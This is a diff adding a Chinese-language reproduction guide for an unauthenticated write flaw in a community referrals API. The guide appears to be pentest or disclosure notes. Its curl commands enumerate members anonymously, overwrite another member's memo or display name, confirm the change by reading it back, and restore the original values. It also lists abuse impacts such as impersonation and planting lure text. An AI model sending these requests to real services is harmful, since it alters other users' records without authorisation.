@@ -1,0 +1,61 @@
+# 社区 referrals/updateMemo 零鉴权写入（IDOR write）
+
+## 前置
+- 目标社区后端可达（示例 HOST 形如 mainnet-<hash>.example.net，路径前缀为一段固定 hash 段）。
+- 前端 API 基址不在页面域上时，先从前端 JS/config 中 grep 出 API 域名。
+- 无需账号、Cookie、Authorization、签名；只需一个已存在的 member 钱包地址。
+- 建议 `--noproxy '*'` 直连，避免本地代理引入假阴性。
+
+## 步骤 1：基线 + 枚举真实 member（只读，匿名）
+```bash
+curl -m25 -sS --noproxy '*' \
+  -H 'Content-Type: application/json' -A "$ARTEX_UA" \
+  -X POST 'https://HOST/9a5415a2333c1/api/v1/community/referrals' \
+  --data '{"offset":0,"limit":100,"member":"0x0000000000000000000000000000000000000001"}'
+```
+返回 200，列表项形如：
+```json
+{"referral":"0x9b29xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx1d99","referralLevel":4,"name":"","memo":""}
+```
+记下目标 member 的原始 name/memo（示例均为空串）。
+
+## 步骤 2：匿名写入 memo
+```bash
+curl -m25 -sS --noproxy '*' \
+  -H 'Content-Type: application/json' \
+  -H 'Origin: https://frontend.example.net' \
+  -A "$ARTEX_UA" \
+  -X POST 'https://HOST/9a5415a2333c1/api/v1/community/referrals/updateMemo' \
+  --data '{"member":"0x9b29xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx1d99","memo":"<UNIQUE_PROBE>","name":""}'
+```
+预期：`HTTP/2 200`，body `true`（响应头可见 `access-control-allow-origin: *`）。
+同样写法把探针放进 `name` 字段可改社区显示名。
+
+## 步骤 3：回读确认（关键判据）
+```bash
+# 同一只读接口回读
+curl -m25 -sS --noproxy '*' -H 'Content-Type: application/json' \
+  -X POST 'https://HOST/9a5415a2333c1/api/v1/community/referrals' \
+  --data '{"offset":0,"limit":100,"member":"0x0000000000000000000000000000000000000001"}'
+# 另一处展示面交叉确认
+curl -m25 -sS --noproxy '*' 'https://HOST/9a5415a2333c1/api/v1/community/referralsMemo' | grep -F '<UNIQUE_PROBE>'
+```
+两处都出现探针串 ⇒ 真实落库；只有 updateMemo 返回 true 而回读无变化 ⇒ 不成立。
+
+## 步骤 4：恢复原值（必做）
+```bash
+curl -m25 -sS --noproxy '*' -H 'Content-Type: application/json' \
+  -X POST 'https://HOST/9a5415a2333c1/api/v1/community/referrals/updateMemo' \
+  --data '{"member":"0x9b29xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx1d99","memo":"","name":""}'
+```
+再次回读，确认 `{"name":"","memo":""}` 与基线一致。
+
+## 判据汇总
+- 成立：零凭据 POST updateMemo → 200/true，且只读接口与该模块展示页均回读到探针值。
+- 不成立信号：401/403；200 但 body 非 true；200/true 但回读无变化（写入被静默丢弃）。
+- 注意：前端 React 转义输出，未见 `dangerouslySetInnerHTML`，**不要**把本发现升格为存储型 XSS。
+
+## 影响与利用边界
+- 任意改写全站社区成员（示例规模约 5.2 万）的公开名称/备注：冒名官方、插入诱导文案、内容篡改。
+- 站内已见他人写入的 JNDI 形态串与超长串，说明该入口长期被匿名滥用且无速率/内容治理。
+- 写入的请求体仅 `{member, memo, name}`，前端只凭 `status==200` 判定成功；因此必须以回读为准。
